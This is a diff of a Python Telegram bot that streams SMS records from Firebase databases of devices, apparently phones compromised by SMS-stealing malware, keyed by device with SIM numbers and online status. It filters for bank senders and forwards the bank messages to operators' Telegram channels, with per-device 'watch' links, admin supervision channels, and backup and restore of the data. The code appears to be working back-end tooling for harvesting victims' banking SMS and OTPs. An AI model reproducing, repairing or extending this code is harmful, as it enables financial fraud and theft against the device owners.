+    "VODAFN","AIRTEL","JIOINF","MTNL","BSNL","TATACL","RELIAN","CROMA",
+    "GOOGL","GOOGLE","TWITTR","FACEBOOK","INSTA","WHATSAPP","LINKDN","SNAPCHAT","TELEGR",
 }
 
 def looks_like_bank_sender(sid):
@@ -338,24 +260,18 @@ def extract_sender_id(frm):
 
 def extract_sender_full(md, body):
     raw_values = []
-    fields = [
-        "originatingAddress", "originating_address",
-        "senderId", "sender_id", "senderAddress", "sender_address",
-        "sender", "from", "address", "source", "origin",
-        "phoneNumber", "phone_number", "msisdn", "number",
-    ]
+    fields = ["originatingAddress","originating_address","senderId","sender_id",
+              "senderAddress","sender_address","sender","from","address","source",
+              "origin","phoneNumber","phone_number","msisdn","number"]
     for f in fields:
         v = md.get(f)
         if v is None or v == "": continue
         if isinstance(v, dict):
-            for inner in ("number", "address", "id", "phone", "phoneNumber", "value", "name"):
+            for inner in ("number","address","id","phone","phoneNumber","value","name"):
                 iv = v.get(inner)
-                if iv:
-                    raw_values.append(str(iv).strip())
-                    break
+                if iv: raw_values.append(str(iv).strip()); break
         elif isinstance(v, list): continue
         else: raw_values.append(str(v).strip())
-
     sender_id, sender_number = "", ""
     for raw in raw_values:
         if not raw: continue
@@ -374,60 +290,48 @@ def extract_sender_full(md, body):
                         sender_id = p; break
                 if not sender_id: sender_id = raw_clean.upper()
             else: sender_id = raw_clean.upper()
-
     if not sender_id:
-        body_stripped = body.strip()
-        m = re.search(r'[-–]\s*([A-Za-z][A-Za-z0-9]{2,10})\s*\.?\s*$', body_stripped)
+        m = re.search(r'[-–]\s*([A-Za-z][A-Za-z0-9]{2,10})\s*\.?\s*$', body.strip())
         if m:
             candidate = m.group(1).upper()
-            common_words = {"THE", "AND", "FOR", "YOU", "ARE", "NOT", "YOUR", "WITH", "THIS", "FROM"}
+            common_words = {"THE","AND","FOR","YOU","ARE","NOT","YOUR","WITH","THIS","FROM"}
             if candidate not in common_words: sender_id = candidate
-
     return sender_id or "—", sender_number or "—"
 
 def is_bank_sms(sender_id, sender_number, body, d):
     if not body: return False, "empty body"
-    body_l = body.lower()
-    m = REJECT_KW.search(body_l)
+    m = REJECT_KW.search(body.lower())
     if m: return False, f"reject: {m.group(0)}"
-
     clean_sid = ""
     if sender_id and sender_id != "—":
         clean_sid = sender_id.upper().strip()
         if "-" in clean_sid:
             parts = clean_sid.split("-")
-            if len(parts[-1]) == 1 and parts[-1] in ("S", "T", "P", "G"):
+            if len(parts[-1]) == 1 and parts[-1] in ("S","T","P","G"):
                 parts = parts[:-1]
             clean_sid = parts[-1].strip()
     if not clean_sid and sender_number and sender_number != "—":
         cand = extract_sender_id(sender_number)
         if looks_like_bank_sender(cand): clean_sid = cand
     if not clean_sid: return False, "no sender id"
-
     if clean_sid in BANK_SENDERS:
         return True, f"sender_id: {clean_sid}"
-
     dynamic = d.get("dynamic_senders", [])
     if clean_sid in dynamic:
         return True, f"learned_sender: {clean_sid}"
-
     if looks_like_bank_sender(clean_sid) and STRONG_BANK_KW.search(body):
-        dynamic.append(clean_sid)
-        d["dynamic_senders"] = dynamic[-500:]
+        dynamic.append(clean_sid); d["dynamic_senders"] = dynamic[-500:]
         return True, f"auto_learned: {clean_sid}"
-
     return False, f"sender {clean_sid} not whitelisted"
 
 # ══════════════════════════════════════════════
-#  IN-MEMORY STORAGE (unlimited firebase, concurrent-safe)
+#  STORAGE
 # ══════════════════════════════════════════════
 _DEF = {
-    "bot_on": True, "users": {}, "fb_log_seen": [],
-    "banned": [], "admins": [OWNER_ID, ADMIN_ID],
-    "dynamic_senders": [],
-    "device_cache": {},      # dev_id -> {phone, model, online, ts}
-    "watch_hashes": {},      # hash -> {fb_url, dev_id, ts}
-    "global_dedup": {},      # "fb_url|dev_id" -> {fp: ts}
+    "bot_on": True, "users": {}, "fb_log_seen": [], "banned": [],
+    "admins": [OWNER_ID, ADMIN_ID], "dynamic_senders": [],
+    "device_cache": {}, "watch_hashes": {}, "global_dedup": {},
+    "dead_firebases": [],
 }
 _DATA = None
 
@@ -469,8 +373,8 @@ def usr(uid, d):
     k = str(uid)
     if k not in d["users"]:
         d["users"][k] = {
-            "firebases": [], "channels": [], "seen_msgs": {}, "username": "",
-            "debug": False, "watching": {},
+            "firebases": [], "channels": [], "seen_msgs": {},
+            "username": "", "debug": False, "watching": {},
             "stats": {"sent": 0, "rejected": 0, "today": 0, "date": ""},
         }
     u = d["users"][k]
@@ -484,7 +388,7 @@ def is_admin(uid, d):
     return uid in ADMINS or uid in d.get("admins", [])
 
 # ══════════════════════════════════════════════
-#  SESSION + ERROR REPORT
+#  SESSION
 # ══════════════════════════════════════════════
 _session = None
 _error_rate = {}
@@ -528,14 +432,10 @@ def _dev_online(dd):
     if dd.get("status") in ("online", "active"): return True
     return False
 
-# ══════════════════════════════════════════════
-#  DEVICE CACHE (phone, model, online)
-# ══════════════════════════════════════════════
 async def get_device_info_cached(fb_url, dev_id, d):
     cache = d.get("device_cache", {}).get(dev_id)
     now = time.time()
-    if cache and now - cache.get("ts", 0) < DEVICE_CACHE_TTL:
-        return cache
+    if cache and now - cache.get("ts", 0) < DEVICE_CACHE_TTL: return cache
     session = get_session()
     dev = await fb_get(session, fb_url, f"/clients/{dev_id}.json")
     if not dev:
@@ -544,14 +444,38 @@ async def get_device_info_cached(fb_url, dev_id, d):
     sims = dev.get("sims", [])
     if isinstance(sims, list) and len(sims) > 0 and isinstance(sims[0], dict):
         phone = sims[0].get("phoneNumber", "—") or "—"
-    info = {
-        "phone": phone,
-        "model": dev.get("modelName", "—"),
-        "online": _dev_online(dev),
-        "ts": now,
-    }
+    info = {"phone": phone, "model": dev.get("modelName", "—"),
+            "online": _dev_online(dev), "ts": now}
     d.setdefault("device_cache", {})[dev_id] = info
     return info
+
+# ══════════════════════════════════════════════
+#  MARK DEAD FIREBASE
+# ══════════════════════════════════════════════
+async def mark_dead_firebase(bot, fb_url, status):
+    d = load()
+    dead = d.setdefault("dead_firebases", [])
+    if fb_url in dead: return
+    dead.append(fb_url); save(d)
+    log.warning(f"[SSE] {fb_url} → {status} — marked DEAD")
+    # Notify all users who have this FB
+    for uid_str, uu in d["users"].items():
+        if fb_url in uu.get("firebases", []):
+            try:
+                await bot.send_message(int(uid_str),
+                    f"⚠️ <b>FIREBASE SUSPENDED</b>\n"
+                    "━━━━━━━━━━━━━━━━━━━\n"
+                    f"🌐 <code>{fb_url}</code>\n"
+                    "━━━━━━━━━━━━━━━━━━━\n"
+                    f"❌ <b>Status {status}</b>\n"
+                    "• Free tier quota cross (402)\n"
+                    "• Billing disabled\n"
+                    "• DB suspended/deleted\n\n"
+                    "🔧 <b>Fix</b>: Firebase Console → Billing → Enable Blaze\n"
+                    "Or use new DB\n\n"
+                    "<i>Stream auto-stopped. Error spam band.</i>",
+                    parse_mode="HTML")
+            except Exception: pass
 
 # ══════════════════════════════════════════════
 #  SSE STREAM
@@ -567,7 +491,11 @@ async def fb_stream_worker(bot, uid, fb_url, session):
             async with session.get(url, headers=headers,
                 timeout=aiohttp.ClientTimeout(total=None, sock_read=None, sock_connect=15)) as resp:
                 if resp.status != 200:
-                    await report_error(bot, f"sse_status:{fb_url}", f"status={resp.status}")
+                    # 401/402/403/404 = permanent error → mark dead, stop worker
+                    if resp.status in (401, 402, 403, 404):
+                        await mark_dead_firebase(bot, fb_url, resp.status)
+                        return
+                    # Other errors → retry with backoff
                     await asyncio.sleep(backoff)
                     backoff = min(backoff * 2, 60); continue
                 backoff = 5
@@ -599,12 +527,11 @@ async def handle_sse_chunk(bot, uid, fb_url, chunk):
     path = payload.get("path", "/")
     data = payload.get("data")
     if not data: return
-    path_lower = path.lower()
-    if "message" in path_lower or "sms" in path_lower:
+    if "message" in path.lower() or "sms" in path.lower():
         await process_message_event(bot, uid, fb_url, path, data)
 
 # ══════════════════════════════════════════════
-#  MESSAGE PROCESSOR (global dedup + fanout)
+#  MESSAGE PROCESSOR
 # ══════════════════════════════════════════════
 async def process_message_event(bot, uid, fb_url, path, data):
     d = load()
@@ -620,11 +547,10 @@ async def process_message_event(bot, uid, fb_url, path, data):
 
     msgs = {}
     if isinstance(data, dict):
-        single_msg_keys = ("body", "message", "text", "content",
-            "smsBody", "messageBody", "smsContent",
-            "from", "sender", "address", "originatingAddress", "timestamp")
+        single_msg_keys = ("body","message","text","content","smsBody","messageBody",
+            "smsContent","from","sender","address","originatingAddress","timestamp")
         if any(k in data for k in single_msg_keys):
-            tail = parts[-1] if parts and parts[-1].lower() not in ("messages", "sms", "clients") else None
+            tail = parts[-1] if parts and parts[-1].lower() not in ("messages","sms","clients") else None
             mid = tail or hashlib.md5(f"{data}".encode("utf-8")).hexdigest()[:16]
             msgs[mid] = data
         else: msgs = data
@@ -643,24 +569,17 @@ async def process_message_event(bot, uid, fb_url, path, data):
         fp_raw = f"{mid}|{body}"
         fp = hashlib.md5(fp_raw.encode("utf-8")).hexdigest()[:16]
 
-        # GLOBAL DEDUP — first stream to see it processes, others skip
         global_key = f"{fb_url}|{dev_id}"
         gseen = d.setdefault("global_dedup", {}).setdefault(global_key, {})
-        if fp in gseen and (now_ts - gseen[fp]) < DEDUP_WINDOW:
-            continue
-        gseen[fp] = now_ts
-        changed = True
-
-        # Cap global dedup
+        if fp in gseen and (now_ts - gseen[fp]) < DEDUP_WINDOW: continue
+        gseen[fp] = now_ts; changed = True
         if len(gseen) > 3000:
             items = sorted(gseen.items(), key=lambda x: x[1] if isinstance(x[1], int) else 0)
             for k, _ in items[:1500]: gseen.pop(k, None)
 
-        # Extract sender
         sender_id, sender_number = extract_sender_full(md, body)
         is_bank, reason = is_bank_sms(sender_id, sender_number, body, d)
 
-        # Timestamp string
         ts_str = "—"
         if ts:
             try:
@@ -669,9 +588,7 @@ async def process_message_event(bot, uid, fb_url, path, data):
                 ts_str = datetime.fromtimestamp(t).strftime("%d/%m/%Y %H:%M:%S")
             except Exception: ts_str = str(ts)
 
-        # Device info (phone + online)
         dev_info = await get_device_info_cached(fb_url, dev_id, d)
-
         safe_body = html.escape(body)
         safe_sid  = html.escape(sender_id or "—")
         safe_snum = html.escape(sender_number or "—")
@@ -680,9 +597,8 @@ async def process_message_event(bot, uid, fb_url, path, data):
         safe_phone = html.escape(dev_info.get("phone", "—"))
         online_icon = "🟢 Online" if dev_info.get("online") else "🔴 Offline"
 
-        # ─── REJECTED (debug) ───
+        # REJECTED
         if not is_bank:
-            # Only users with debug ON, who have this FB
             for uid_str, uu in d["users"].items():
                 try: tuid = int(uid_str)
                 except: continue
@@ -711,20 +627,14 @@ async def process_message_event(bot, uid, fb_url, path, data):
                 uu["stats"]["rejected"] = uu["stats"].get("rejected", 0) + 1
             continue
 
-        # ─── ACCEPTED BANK SMS ───
-        # Body render with premium emoji replacement
+        # ACCEPTED
         body_escaped, has_emoji = replace_emojis_body(body)
-        if has_emoji:
-            body_render = f"<blockquote>{body_escaped}</blockquote>"
-        else:
-            body_render = f"<code>{body_escaped}</code>"
+        body_render = f"<blockquote>{body_escaped}</blockquote>" if has_emoji else f"<code>{body_escaped}</code>"
 
-        # Generate watch hash
         watch_hash = hashlib.md5(f"{fb_url}|{dev_id}".encode()).hexdigest()[:16]
         wh_data = d.setdefault("watch_hashes", {})
         if watch_hash not in wh_data:
             wh_data[watch_hash] = {"fb_url": fb_url, "dev_id": dev_id, "ts": now_ts}
-            # Cap
             if len(wh_data) > 1000:
                 items = sorted(wh_data.items(), key=lambda x: x[1]["ts"])[:len(wh_data)-1000]
                 for k, _ in items: wh_data.pop(k, None)
@@ -741,30 +651,26 @@ async def process_message_event(bot, uid, fb_url, path, data):
             f"{e(E_BANK, '🏦')} <b>Sender ID</b> : <code>{safe_sid}</code>\n"
             f"{e(E_CALL, '📞')} <b>Sender</b> : <code>{safe_snum}</code>\n"
             "━━━━━━━━━━━━━━━━━━━\n"
-            f"{e(E_BOLT, '⚡')} <b>SMS</b> :\n"
-            f"{body_render}\n"
+            f"{e(E_BOLT, '⚡')} <b>SMS</b> :\n{body_render}\n"
             "━━━━━━━━━━━━━━━━━━━\n"
             f"{collapse_footer()}"
         )
 
-        # Watch button
+        # ✅ FIX: Explicit InlineKeyboardMarkup construction
         kb = None
         if _BOT_USERNAME:
             watch_url = f"https://t.me/{_BOT_USERNAME}?start=watch_{watch_hash}"
-            kb = InlineKeyboardMarkup().add(
-                InlineKeyboardButton("📩 Show new messages", url=watch_url)
-            )
+            kb = InlineKeyboardMarkup(inline_keyboard=[[
+                InlineKeyboardButton(text="📩 Show new messages", url=watch_url)
+            ]])
 
-        # ─── FANOUT ───
-        # 1. All users who have this FB (their channels)
+        # FANOUT: user channels + supervisor channels
         target_channels = {}
         for uid_str, uu in d["users"].items():
             if fb_url in uu.get("firebases", []):
                 for ch in uu.get("channels", []):
                     cid = ch.get("id")
                     if cid: target_channels[cid] = ch
-
-        # 2. Supervisor: admin/owner channels (even if they don't have this FB)
         supervisor_ids = {OWNER_ID, ADMIN_ID} | set(d.get("admins", []))
         for sid in supervisor_ids:
             sid_u = usr(sid, d)
@@ -773,7 +679,6 @@ async def process_message_event(bot, uid, fb_url, path, data):
                 if cid and cid not in target_channels:
                     target_channels[cid] = ch
 
-        # 3. Send to all unique channels
         for ch_id in target_channels:
             try:
                 await bot.send_message(ch_id, text, parse_mode="HTML", reply_markup=kb)
@@ -781,7 +686,7 @@ async def process_message_event(bot, uid, fb_url, path, data):
             except Exception as ex:
                 log.warning(f"channel {ch_id} err: {ex}")
 
-        # 4. Watching users — send to DM
+        # Watching users DM
         for uid_str, uu in d["users"].items():
             for wh, wd in uu.get("watching", {}).items():
                 if wd.get("fb_url") == fb_url and wd.get("dev_id") == dev_id:
@@ -790,7 +695,6 @@ async def process_message_event(bot, uid, fb_url, path, data):
                     except Exception: pass
                     break
 
-        # Stats (per user with this FB)
         today = datetime.now().strftime("%Y-%m-%d")
         for uid_str, uu in d["users"].items():
             if fb_url in uu.get("firebases", []):
@@ -799,10 +703,11 @@ async def process_message_event(bot, uid, fb_url, path, data):
                     uu["stats"]["date"] = today; uu["stats"]["today"] = 0
                 uu["stats"]["today"] += 1
 
-    if changed:
-        save(d)
+    if changed: save(d)
 
 def ensure_stream(bot, uid, fb_url, session):
+    d = load()
+    if fb_url in d.get("dead_firebases", []): return  # skip dead
     key = (uid, fb_url)
     t = _stream_tasks.get(key)
     if t and not t.done(): return
@@ -821,6 +726,7 @@ class S(StatesGroup):
     broadcast_msg = State()
     bcast_target = State()
     rmfb_input = State()
+    restore_file = State()
 
 KNOWN_BUTTONS = {
     "🔥 Add Firebase", "📡 Add Channel",
@@ -847,22 +753,25 @@ def kb_cancel():
     return ReplyKeyboardMarkup(keyboard=[[KeyboardButton(text="❌ Cancel")]], resize_keyboard=True)
 
 def kb_rm_firebases(u, start=0, count=20):
-    kb = []
+    rows = []
     for i, url in enumerate(u["firebases"][start:start+count]):
-        kb.append([InlineKeyboardButton(text=f"🗑 {start+i+1}. {url[:40]}", callback_data=f"rm_fb:{start+i}")])
-    return InlineKeyboardMarkup(inline_keyboard=kb) if kb else None
+        rows.append([InlineKeyboardButton(text=f"🗑 {start+i+1}. {url[:40]}", callback_data=f"rm_fb:{start+i}")])
+    return InlineKeyboardMarkup(inline_keyboard=rows) if rows else None
 
 def kb_rm_channels(u):
-    kb = []
+    rows = []
     for i, c in enumerate(u["channels"]):
-        kb.append([InlineKeyboardButton(text=f"🗑 {i+1}. {c['title'][:40]}", callback_data=f"rm_ch:{i}")])
-    return InlineKeyboardMarkup(inline_keyboard=kb) if kb else None
+        rows.append([InlineKeyboardButton(text=f"🗑 {i+1}. {c['title'][:40]}", callback_data=f"rm_ch:{i}")])
+    return InlineKeyboardMarkup(inline_keyboard=rows) if rows else None
 
 def kb_admin():
     return InlineKeyboardMarkup(inline_keyboard=[
-        [InlineKeyboardButton(text="👥 Users", callback_data="adm:users")],
-        [InlineKeyboardButton(text="📊 Stats", callback_data="adm:stats")],
+        [InlineKeyboardButton(text="👥 Users", callback_data="adm:users"),
+         InlineKeyboardButton(text="📊 Stats", callback_data="adm:stats")],
         [InlineKeyboardButton(text="📢 Broadcast", callback_data="adm:bcast")],
+        [InlineKeyboardButton(text="📦 Backup File", callback_data="adm:backup"),
+         InlineKeyboardButton(text="♻️ Restore", callback_data="adm:restore")],
+        [InlineKeyboardButton(text="🔍 Dead Firebase", callback_data="adm:dead")],
     ])
 
 def kb_bcast_target():
@@ -874,6 +783,13 @@ def kb_bcast_target():
             [KeyboardButton(text="❌ Cancel")],
         ], resize_keyboard=True)
 
+def kb_add_channel(cid, ctitle):
+    """Keyboard for forwarded channel confirmation."""
+    short_title = ctitle[:25] if ctitle else str(cid)
+    return InlineKeyboardMarkup(inline_keyboard=[[
+        InlineKeyboardButton(text=f"✅ Add {short_title}", callback_data=f"addch:{cid}")
+    ]])
+
 # ══════════════════════════════════════════════
 #  FORCE JOIN
 # ══════════════════════════════════════════════
@@ -884,28 +800,29 @@ async def check_joined(bot, uid):
         return m.status not in ("left", "kicked", "banned", "restricted")
     except Exception: return False
 
-# ══════════════════════════════════════════════
-#  RESOLVE CHAT
-# ══════════════════════════════════════════════
 async def resolve_chat(bot, text):
     text = text.strip()
     try:
         if text.lstrip("-").isdigit():
             c = await bot.get_chat(int(text))
-            return c.id, c.title or str(c.id)
+            return c.id, c.title or str(c.id), None
         if "t.me/" in text or "telegram.me/" in text:
-            slug = re.split(r"t(?:elegram)?\.me/", text, maxsplit=1)[-1].split("/")[0]
-            if slug.startswith("+") or slug == "joinchat":
-                try: c = await bot.get_chat(text); return c.id, c.title or str(c.id)
-                except Exception: return None, None
+            if "+" in text or "joinchat/" in text:
+                return None, None, "private_invite"
+            slug = re.split(r"t(?:elegram)?\.me/", text, maxsplit=1)[-1].split("/")[0].split("?")[0]
+            if not slug: return None, None, "bad_link"
             c = await bot.get_chat(f"@{slug}")
-            return c.id, c.title or str(c.id)
+            return c.id, c.title or str(c.id), None
         if not text.startswith("@"): text = f"@{text}"
         c = await bot.get_chat(text)
-        return c.id, c.title or str(c.id)
+        return c.id, c.title or str(c.id), None
     except Exception as ex:
+        err_str = str(ex).lower()
+        if "chat not found" in err_str: return None, None, "not_found"
+        if "bot is not a member" in err_str or "not enough rights" in err_str or "chat_write_forbidden" in err_str:
+            return None, None, "not_admin"
         log.warning(f"resolve_chat err: {ex}")
-        return None, None
+        return None, None, f"error: {err_str[:60]}"
 
 # ══════════════════════════════════════════════
 #  BROADCAST
@@ -919,8 +836,7 @@ async def do_broadcast(bot, uid, msg, target):
     for uu in d["users"].values():
         for c in uu.get("channels", []):
             cid = c.get("id")
-            if cid and cid not in seen_ch:
-                seen_ch.add(cid); channel_ids.append(cid)
+            if cid and cid not in seen_ch: seen_ch.add(cid); channel_ids.append(cid)
     if target == "users": targets = user_ids
     elif target == "channels": targets = channel_ids
     else: targets = user_ids + channel_ids
@@ -951,7 +867,7 @@ async def do_broadcast(bot, uid, msg, target):
 R = Router()
 
 @R.callback_query()
-async def cb_handler(cb: CallbackQuery, bot: Bot):
+async def cb_handler(cb: CallbackQuery, bot: Bot, state: FSMContext):
     uid = cb.from_user.id
     data = cb.data or ""
     d = load(); u = usr(uid, d)
@@ -960,13 +876,38 @@ async def cb_handler(cb: CallbackQuery, bot: Bot):
         if data.startswith("unwatch:"):
             wh = data[8:]
             if wh in u.get("watching", {}):
-                del u["watching"][wh]
-                save(d)
+                del u["watching"][wh]; save(d)
                 await cb.answer("✅ Stopped")
                 try: await cb.message.edit_text("⏹ <b>Stopped watching.</b>", parse_mode="HTML")
-                except: pass
-            else:
-                await cb.answer("Not watching")
+                except Exception: pass
+            else: await cb.answer("Not watching")
+            return
+
+        # ─── ADD CHANNEL FROM FORWARD ───
+        if data.startswith("addch:"):
+            try: cid = int(data[6:])
+            except Exception: await cb.answer("Invalid"); return
+            if not is_allowed(uid):
+                await cb.answer("No access", show_alert=True); return
+            if any(c["id"] == cid for c in u["channels"]):
+                await cb.answer("Already added"); return
+            ctitle = str(cid)
+            try:
+                c = await bot.get_chat(cid)
+                ctitle = c.title or ctitle
+            except Exception: pass
+            u["channels"].append({"id": cid, "title": ctitle})
+            save(d)
+            await cb.answer("✅ Added!")
+            try:
+                await cb.message.edit_text(
+                    f"{e(E_GREEN_CHECK, '✅')} <b>CHANNEL ADDED</b>\n"
+                    "━━━━━━━━━━━━━━━━━━━\n"
+                    f"{e(E_TV, '📺')} <b>Title</b> : {html.escape(ctitle)}\n"
+                    f"🆔 <b>ID</b> : <code>{cid}</code>\n"
+                    "🟢 Bank transactions will be forwarded here.",
+                    parse_mode="HTML")
+            except Exception: pass
             return
 
         if data.startswith("rm_fb:"):
@@ -1039,12 +980,14 @@ async def cb_handler(cb: CallbackQuery, bot: Bot):
             total_ch = sum(len(uu.get("channels", [])) for uu in d["users"].values())
             total_sent = sum(uu.get("stats", {}).get("sent", 0) for uu in d["users"].values())
             watching_count = sum(len(uu.get("watching", {})) for uu in d["users"].values())
+            dead_count = len(d.get("dead_firebases", []))
             try:
                 await cb.message.edit_text(
                     f"📊 <b>GLOBAL STATS</b>\n"
                     "━━━━━━━━━━━━━━━━━━━\n"
                     f"👥 Users : {len(d['users'])}\n"
                     f"🔥 Firebases : {total_fb}\n"
+                    f"💀 Dead : {dead_count}\n"
                     f"📺 Channels : {total_ch}\n"
                     f"💬 Sent : {total_sent}\n"
                     f"👀 Watching : {watching_count}\n"
@@ -1057,7 +1000,78 @@ async def cb_handler(cb: CallbackQuery, bot: Bot):
         if data == "adm:bcast":
             if not is_admin(uid, d): await cb.answer("Denied", show_alert=True); return
             await cb.answer()
-            try: await cb.message.answer("📢 Use the Broadcast button in main menu.")
+            try: await cb.message.answer("📢 Use Broadcast button in main menu.")
+            except Exception: pass
+            return
+
+        # ─── BACKUP FILE ───
+        if data == "adm:backup":
+            if not is_admin(uid, d): await cb.answer("Denied", show_alert=True); return
+            await cb.answer("📦 Sending backup...")
+            try:
+                ts = datetime.now().strftime("%Y%m%d_%H%M%S")
+                # Current data snapshot
+                with open(DATA_FILE, "w") as f: json.dump(d, f, indent=2)
+                await cb.message.answer_document(
+                    FSInputFile(DATA_FILE, filename=f"backup_{ts}.json"),
+                    caption=(f"📦 <b>Backup File</b>\n"
+                             f"🕐 {datetime.now().strftime('%d/%m/%Y %H:%M')}\n"
+                             f"👥 Users: {len(d['users'])}\n"
+                             f"🔥 Firebases: {sum(len(uu.get('firebases',[])) for uu in d['users'].values())}\n"
+                             f"📦 Size: {os.path.getsize(DATA_FILE)} bytes\n\n"
+                             f"<i>Save this file. If bot crashes, upload it to restore.</i>\n"
+                             f"💎 <b>{BOT_NAME}</b>"),
+                    parse_mode="HTML")
+            except Exception as ex:
+                await cb.message.answer(f"❌ Backup failed: {ex}")
+            return
+
+        # ─── RESTORE ───
+        if data == "adm:restore":
+            if not is_admin(uid, d): await cb.answer("Denied", show_alert=True); return
+            await state.set_state(S.restore_file)
+            await cb.answer()
+            await cb.message.answer(
+                "♻️ <b>RESTORE DATA</b>\n"
+                "━━━━━━━━━━━━━━━━━━━\n"
+                "Upload a backup <code>.json</code> file now.\n\n"
+                "⚠️ <b>Will REPLACE all current data:</b>\n"
+                "• Users, firebases, channels\n"
+                "• Admins, banned, dynamic senders\n"
+                "• Watch states, stats\n\n"
+                "Send /cancel to abort.",
+                parse_mode="HTML")
+            return
+
+        # ─── DEAD FIREBASE LIST ───
+        if data == "adm:dead":
+            if not is_admin(uid, d): await cb.answer("Denied", show_alert=True); return
+            dead = d.get("dead_firebases", [])
+            if not dead:
+                await cb.answer("No dead firebases"); return
+            lines = [f"• <code>{html.escape(u_)}</code>" for u_ in dead[:20]]
+            total_dead = len(dead)
+            note = f"\n... and {total_dead - 20} more" if total_dead > 20 else ""
+            kb_clear = InlineKeyboardMarkup(inline_keyboard=[[
+                InlineKeyboardButton(text="🗑 Clear all dead", callback_data="adm:clear_dead")
+            ]])
+            try:
+                await cb.message.edit_text(
+                    f"💀 <b>DEAD FIREBASES ({total_dead})</b>\n"
+                    "━━━━━━━━━━━━━━━━━━━\n"
+                    + "\n".join(lines) + note +
+                    "\n━━━━━━━━━━━━━━━━━━━\n"
+                    "<i>These returned 401/402/403/404. Streams stopped.</i>",
+                    parse_mode="HTML", reply_markup=kb_clear)
+            except Exception: pass
+            await cb.answer(); return
+
+        if data == "adm:clear_dead":
+            if not is_admin(uid, d): await cb.answer("Denied", show_alert=True); return
+            count = len(d.get("dead_firebases", []))
+            d["dead_firebases"] = []; save(d)
+            await cb.answer(f"Cleared {count}")
+            try: await cb.message.edit_text(f"✅ Cleared {count} dead firebases.", parse_mode="HTML")
             except Exception: pass
             return
 
@@ -1068,51 +1082,40 @@ async def cb_handler(cb: CallbackQuery, bot: Bot):
         except Exception: pass
 
 # ══════════════════════════════════════════════
-#  /start (handles watch_HASH + normal)
+#  /start
 # ══════════════════════════════════════════════
 @R.message(Command("start"))
 async def cmd_start(msg: Message, state: FSMContext, bot: Bot):
     await state.clear()
     uid = msg.from_user.id; d = load()
     text = msg.text or ""
-
     if uid in d.get("banned", []):
         await msg.answer("🚫 You are banned."); return
-
     if not d.get("bot_on", True) and not is_admin(uid, d):
         await msg.answer("🔴 Bot is currently OFF. Contact admin."); return
-
     if not await check_joined(bot, uid):
         await msg.answer("🔒 <b>ACCESS DENIED</b>\n\nJoin our channel first:\n"
                          f"👉 {FORCE_CH_LINK}\n\nThen /start again.", parse_mode="HTML"); return
+    u = usr(uid, d); u["username"] = msg.from_user.username or ""
 
-    u = usr(uid, d)
-    u["username"] = msg.from_user.username or ""
-
-    # ─── WATCH HANDLER ───
     parts = text.split()
     if len(parts) >= 2 and parts[1].startswith("watch_"):
         wh = parts[1][6:]
         wh_data = d.get("watch_hashes", {}).get(wh)
         if not wh_data:
             await msg.answer("❌ <b>Invalid or expired watch link.</b>", parse_mode="HTML"); return
-        fb_url = wh_data["fb_url"]
-        dev_id = wh_data["dev_id"]
+        fb_url = wh_data["fb_url"]; dev_id = wh_data["dev_id"]
         if fb_url not in u.get("firebases", []):
-            await msg.answer(
-                "❌ <b>You don't have access to this device.</b>\n\n"
-                f"Add this Firebase first:\n<code>{html.escape(fb_url)}</code>",
-                parse_mode="HTML"); return
+            await msg.answer("❌ <b>No access to this device.</b>\n\nAdd Firebase first:\n"
+                             f"<code>{html.escape(fb_url)}</code>", parse_mode="HTML"); return
         if wh in u.get("watching", {}):
             await msg.answer("👀 You're already watching this device."); return
-
-        u.setdefault("watching", {})[wh] = {
-            "fb_url": fb_url, "dev_id": dev_id, "ts": time.time(),
-        }
+        u.setdefault("watching", {})[wh] = {"fb_url": fb_url, "dev_id": dev_id, "ts": time.time()}
         save(d)
-        kb = InlineKeyboardMarkup().add(
-            InlineKeyboardButton("⏹ Stop Watching", callback_data=f"unwatch:{wh}")
-        )
+        # FIX: explicit inline_keyboard
+        kb = InlineKeyboardMarkup(inline_keyboard=[[
+            InlineKeyboardButton(text="⏹ Stop Watching", callback_data=f"unwatch:{wh}")
+        ]])
         await msg.answer(
             f"👀 <b>Now Watching Device</b>\n"
             "━━━━━━━━━━━━━━━━━━━\n"
@@ -1150,6 +1153,59 @@ async def bcast_any(msg: Message, state: FSMContext, bot: Bot):
     await do_broadcast(bot, uid, msg, target)
     await msg.answer("✅ Broadcast finished.", reply_markup=kb_main(uid, d))
 
+# ══════════════════════════════════════════════
+#  DOCUMENT HANDLER (restore)
+# ══════════════════════════════════════════════
+@R.message(S.restore_file, F.document)
+async def handle_restore_doc(msg: Message, state: FSMContext, bot: Bot):
+    uid = msg.from_user.id; d = load()
+    if not is_admin(uid, d): await state.clear(); return
+    try:
+        file = await bot.get_file(msg.document.file_id)
+        file_bytes = await bot.download_file(file.file_path)
+        new_data = json.loads(file_bytes)
+        if not isinstance(new_data, dict) or "users" not in new_data:
+            await msg.answer("❌ <b>Invalid backup file</b> — not a valid bot data JSON.",
+                             reply_markup=kb_main(uid, d))
+            await state.clear(); return
+        # Apply
+        global _DATA
+        _DATA = new_data
+        for k, v in _DEF.items(): _DATA.setdefault(k, deepcopy(v))
+        for a in (OWNER_ID, ADMIN_ID):
+            if a not in _DATA["admins"]: _DATA["admins"].append(a)
+        # Rewrite file
+        with open(DATA_FILE, "w") as f: json.dump(_DATA, f, indent=2)
+        await state.clear()
+        await msg.answer(
+            f"{e(E_GREEN_CHECK, '✅')} <b>DATA RESTORED!</b>\n"
+            "━━━━━━━━━━━━━━━━━━━\n"
+            f"👥 Users: {len(_DATA.get('users', {}))}\n"
+            f"🔥 Firebases: {sum(len(uu.get('firebases',[])) for uu in _DATA.get('users',{}).values())}\n"
+            f"📺 Channels: {sum(len(uu.get('channels',[])) for uu in _DATA.get('users',{}).values())}\n"
+            f"🏦 Learned: {len(_DATA.get('dynamic_senders', []))}\n\n"
+            "🔄 <i>Restart recommended to reload all streams.\n"
+            "Send /restart or upload new firebases.</i>",
+            parse_mode="HTML", reply_markup=kb_main(uid, d))
+    except json.JSONDecodeError as jex:
+        await msg.answer(f"❌ <b>Invalid JSON:</b> <code>{jex}</code>", parse_mode="HTML")
+        await state.clear()
+    except Exception as ex:
+        await msg.answer(f"❌ <b>Restore failed:</b> <code>{ex}</code>", parse_mode="HTML")
+        await state.clear()
+
+@R.message(S.restore_file, F.text)
+async def handle_restore_text(msg: Message, state: FSMContext, bot: Bot):
+    uid = msg.from_user.id
+    if msg.text and msg.text.strip() in ("❌ Cancel", "/cancel"):
+        await state.clear()
+        await msg.answer("Cancelled.", reply_markup=kb_main(uid, load()))
+        return
+    await msg.answer("📎 Please upload a .json file, or /cancel.")
+
+# ══════════════════════════════════════════════
+#  TEXT HANDLER
+# ══════════════════════════════════════════════
 @R.message(F.text)
